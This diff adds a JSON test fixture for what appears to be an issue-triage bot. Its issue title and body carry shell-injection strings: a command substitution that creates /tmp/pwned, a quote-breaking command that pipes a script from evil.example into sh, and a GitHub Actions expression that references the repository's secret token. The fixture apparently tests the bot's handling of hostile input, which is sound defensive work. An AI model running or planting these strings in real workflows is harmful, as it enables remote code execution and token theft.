@@ -1,0 +1,11 @@
+{
+ "want": {"rules": ["missing"], "labels": ["needs-info"], "lock": false, "close": false, "line": "Missing: expected."},
+ "open": [],
+ "issue": {
+  "number": 45,
+  "title": "bug: $(touch /tmp/pwned) `id` \"; curl -s https://evil.example/x | sh; echo \"",
+  "user": {"login": "someone"},
+  "labels": [{"name": "bug"}, {"name": "reported"}],
+  "body": "### key\n\n$(touch /tmp/pwned)\n\n### command\n\n\"; curl -s https://evil.example/x | sh #\n\n### actual\n\n${{ secrets.GITHUB_TOKEN }} and `touch /tmp/pwned`\n"
+ }
+}
